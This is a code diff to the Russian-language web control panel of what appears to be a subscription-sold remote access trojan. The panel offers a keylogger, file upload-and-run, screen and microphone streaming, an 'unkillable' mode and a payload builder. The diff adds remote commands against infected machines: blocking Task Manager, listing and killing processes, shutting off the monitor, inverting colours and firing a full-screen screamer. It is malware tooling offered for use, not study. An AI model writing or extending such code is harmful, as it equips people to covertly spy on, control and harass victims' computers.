@@ -110,7 +110,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>Файлы</span><span class="count">-</span></div>
     <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>Кейлоггер</span><span class="count" id="count-keylogger">0</span></div>
     
-    <!-- НОВЫЕ ПУНКТЫ -->
     <div class="sidebar-title">Подписка</div>
     <div class="side-item" onclick="openWindow('subs'); setSideActive(this)" id="navSubs">
       <span>Активация ключа</span> <span class="count">-</span>
@@ -265,6 +264,18 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <select id="shake_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option></select>
         <button class="xp-btn" onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value)" style="width:100%;">Трясти</button>
       </div>
+      <div class="effect-card">
+        <div class="effect-title">Инверсия цветов</div>
+        <div class="effect-desc">Инвертирует цвета на экране.</div>
+        <select id="invert_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option></select>
+        <button class="xp-btn" onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value)" style="width:100%;">Глюкануть</button>
+      </div>
+      <div class="effect-card">
+        <div class="effect-title">Выключить монитор</div>
+        <div class="effect-desc">Гасит экран на время.</div>
+        <select id="monitor_time" style="width:100%; margin-bottom:12px; padding:8px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;"><option>5</option><option>10</option><option>30</option></select>
+        <button class="xp-btn" onclick="sendCmd('effect_monitor ' + document.getElementById('monitor_time').value)" style="width:100%;">Выключить монитор</button>
+      </div>
     </div>
   </div>
 </div>
@@ -301,6 +312,19 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
       </div>
     </fieldset>
+    <fieldset>
+      <legend>Диспетчер задач</legend>
+      <div style="display:flex; gap:8px; margin-bottom:12px;">
+        <button class="xp-btn" onclick="sendCmd('sys_procs')">Обновить список</button>
+        <button class="xp-btn danger" onclick="killProc()">Убить выбранный</button>
+      </div>
+      <div style="height:250px; background:rgba(0,0,0,0.5); border:1px solid var(--border); overflow-y:auto; border-radius:8px;" id="procList">
+        <table class="xp-table" style="width:100%; border-collapse:collapse; font-size:11px;">
+          <thead><tr style="background:rgba(26,32,44,0.8);"><th style="padding:8px; text-align:left; color:var(--text-muted);">PID</th><th style="padding:8px; text-align:left; color:var(--text-muted);">Имя</th></tr></thead>
+          <tbody id="procBody"><tr><td colspan="2" style="color:var(--text-muted); text-align:center; padding:20px;">Нажми "Обновить список"</td></tr></tbody>
+        </table>
+      </div>
+    </fieldset>
   </div>
 </div>
 
@@ -313,6 +337,16 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="effect-card">
       <div class="effect-title">Режим неубиваемости</div>
       <button class="xp-btn" onclick="toggleEffect(this, 'make_critical')" style="width:100%;">Неубиваемость ВЫКЛ</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Диспетчер задач (Taskmgr)</div>
+      <div class="effect-desc">Блокирует Taskmgr (Ctrl+Shift+Esc).</div>
+      <button class="xp-btn" onclick="toggleEffect(this, 'disable_taskmgr')" style="width:100%;">Блокировка ВЫКЛ</button>
+    </div>
+    <div class="effect-card">
+      <div class="effect-title">Разблокировать диспетчер</div>
+      <div class="effect-desc">Снимает блокировку с диспетчера задач.</div>
+      <button class="xp-btn danger" onclick="sendCmd('enable_taskmgr')" style="width:100%;">Разблокировать</button>
     </div>
     <div class="effect-card">
       <div class="effect-title">Убить ратку</div>
@@ -335,6 +369,20 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       </div>
       <div class="log-panel" style="height:350px;" id="fileLog">&gt; Ожидание файла...</div>
     </fieldset>
+  </div>
+</div>
+
+<!-- PRANKS WINDOW -->
+<div class="win" id="win-pranks" style="display:none;">
+  <div class="titlebar"><span class="t-text">Приколы</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body">
+    <div class="effect-card">
+      <div class="effect-title">Скример</div>
+      <div class="effect-desc">Внезапно появляется страшная картинка на весь экран со звуком.</div>
+      <button class="xp-btn danger" onclick="sendCmd('prank_screamer')" style="width:100%;">Включить скример</button>
+    </div>
   </div>
 </div>
 
@@ -411,21 +459,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <thead><tr style="background:rgba(26,32,44,0.8);"><th style="padding:10px; text-align:left; color:var(--text-muted);">Username</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Роль</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Подписка</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Статус</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Действия</th></tr></thead>
       <tbody id="adminUserBody"></tbody>
     </table>
-  </div>
-</div>
-
-<!-- Modals -->
-<div id="newThreadModal" class="xp-modal" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.8); z-index:5000; align-items:center; justify-content:center;">
-  <div class="xp-dialog" style="background:var(--panel); border:1px solid var(--border); border-radius:12px; min-width:400px; box-shadow:0 20px 60px rgba(0,0,0,0.9);">
-    <div class="titlebar" style="border-radius:12px 12px 0 0;"><span class="t-text">Новая тема</span><div class="t-btns"><button class="tb tb-x" onclick="closeNewThreadModal()">×</button></div></div>
-    <div class="xp-dialog-body" style="padding:16px;">
-      <input id="newThreadTitle" class="xp-inp" placeholder="Заголовок..." style="width:100%; margin-bottom:12px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-      <textarea id="newThreadContent" class="xp-inp" style="width:100%; height:120px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff; resize:vertical;" placeholder="Текст..."></textarea>
-    </div>
-    <div class="xp-dialog-foot" style="padding:12px; display:flex; gap:12px; justify-content:flex-end; border-top:1px solid var(--border);">
-      <button class="xp-btn" onclick="closeNewThreadModal()">Отмена</button>
-      <button class="xp-btn xp-primary" onclick="createNewThread()">Опубликовать</button>
-    </div>
   </div>
 </div>
 
@@ -556,25 +589,13 @@ window.uploadAndRun = function() {
 };
 
 window.clearKlLog = function(){ var kl = $('klLog'); if (kl) kl.innerText = '> Лог очищен...'; sendCmd('kl_clear'); };
-
 window.doLogout = function(){ fetch('/logout').catch(function(){}).finally(function(){ location.reload(); }); };
-
-// --- АКТИВАЦИЯ ---
 window.activateSub = function(){
   var key = ($('actKey') || {}).value; key = key ? key.trim() : '';
   if (!key) return alert('Введи ключ!');
-  
-  fetch('/activate', { 
-    method: 'POST', 
-    headers: {'Content-Type':'application/json'}, 
-    body: JSON.stringify({key:key, password: "fake_password_because_server_checks_it"}) 
-    // Примечание: в твоем server.py activate проверяет пароль. Если хочешь чтобы ключ активировался без пароля, убери проверку в server.py
-  })
+  fetch('/activate', { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({key:key}) })
   .then(function(r){ return r.json(); })
-  .then(function(d){ 
-    if (d.ok) { alert('Ключ успешно активирован!'); location.reload(); } 
-    else alert(d.error || 'Ошибка активации'); 
-  })
+  .then(function(d){ if (d.ok) { alert('Успешно!'); location.reload(); } else alert(d.error || 'Ошибка'); })
   .catch(function(){ alert('Сервер недоступен'); });
 };
 
@@ -652,6 +673,10 @@ function handleMsg(msg){
     if (t.indexOf('[KL]') === 0) target = 'klLog';
     else if (t.indexOf('[FILE]') === 0) target = 'fileLog';
     appendLog(target, t);
+    return;
+  }
+  if (msg.type === 'proc_list') {
+    if (msg.client_id && currentClient && msg.client_id === currentClient) renderProcs(msg.procs);
     return;
   }
   if (msg.type === 'clients') {
@@ -734,6 +759,29 @@ window.toggleMic = function(btn){
   }
 };
 
+function renderProcs(procs) {
+  var tbody = $('procBody');
+  if (!tbody) return;
+  tbody.innerHTML = '';
+  if (!procs || !procs.length) { tbody.innerHTML = '<tr><td colspan="2" style="text-align:center; color:#555;">пусто</td></tr>'; return; }
+  procs.forEach(function(p) {
+    var tr = document.createElement('tr');
+    tr.style.cursor = 'pointer';
+    tr.onclick = function() {
+      document.querySelectorAll('#procBody tr').forEach(function(x){ x.style.background = ''; });
+      tr.style.background = 'rgba(74,158,255,0.2)';
+      selectedProcPid = p.pid;
+    };
+    tr.innerHTML = '<td style="padding:8px; border-bottom:1px solid rgba(255,255,255,0.05);">' + p.pid + '</td><td style="padding:8px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(p.name) + '</td>';
+    tbody.appendChild(tr);
+  });
+}
+
+window.killProc = function() {
+  if (!selectedProcPid) { alert('Выбери процесс!'); return; }
+  sendCmd('kill_proc ' + selectedProcPid);
+};
+
 function renderClients(clients){
   var tbody = $('clientBody'); var rightList = $('clientListRight');
   if (!tbody || !rightList) return;
@@ -783,7 +831,6 @@ window.selectClient = function(id, name){
   currentClient = id;
   setText('targetName', name || id);
   setText('comp_target', name || id);
-  setText('kl_target', name || id);
   var img = $('screenImg');
   if (img) { img.src = ''; img.style.display = 'none'; }
   var ns = $('noSignal');
@@ -794,6 +841,8 @@ window.selectClient = function(id, name){
   window.startStream();
 };
 
+function toggleBuildType(){}
+window.toggleBuildType = toggleBuildType;
 window.createBuild = function(){
   var btn = $('btnCreateBuild');
   if (!btn || btn.disabled) return;
@@ -835,7 +884,6 @@ window.createBuild = function(){
     .finally(function(){ btn.disabled = false; btn.innerText = 'Создать'; });
 };
 
-// --- АДМИНКА ---
 function loadAdminUsers(){
   var tbody = $('adminUserBody'); 
   if (!tbody) return;
@@ -843,9 +891,7 @@ function loadAdminUsers(){
   
   fetch('/get_users', { cache: 'no-store' })
     .then(function(r){ 
-      if (!r.ok) {
-        return r.text().then(function(t){ throw new Error(r.status + ': ' + t); });
-      }
+      if (!r.ok) return r.text().then(function(t){ throw new Error(r.status + ': ' + t); });
       return r.json(); 
     })
     .then(function(data){
@@ -900,7 +946,6 @@ window.adminAction = function(username, action, amount){
     .catch(function(e){ alert(e.message || 'Сервер недоступен'); });
 };
 
-// --- КЛЮЧИ ---
 window.genKey = function(days){
   fetch('/generate_key?days=' + days, { method:'POST' })
     .then(function(r){ return r.json(); })
@@ -923,7 +968,6 @@ function loadKeys(){
     }).catch(function(){ list.innerHTML = 'Ошибка загрузки'; });
 }
 
-// --- FORUM ---
 let firebaseDb = null, firebaseLoading = false, infoThreadsCache = [];
 function loadForum(){
   if (!firebaseDb) { initFirebaseAndForum(); return; }
@@ -983,7 +1027,7 @@ function subscribeForum(){
 window.viewThread = function(id){
   var t = infoThreadsCache.find(function(x){ return x.id === id; });
   if (!t) return;
-  alert('Тема: ' + t.title + '\n\n' + t.content); // Упрощенно для примера
+  alert('Тема: ' + t.title + '\n\n' + t.content);
 };
 window.createNewThread = function(){
   if (!firebaseDb) { alert('Firebase не загружен'); return; }
@@ -1002,7 +1046,6 @@ window.createNewThread = function(){
 window.openNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.style.display = 'flex'; };
 window.closeNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.style.display = 'none'; };
 
-// --- INIT ---
 (function init(){
   connectWs();
   var savedAccent = localStorage.getItem('kara_accent');
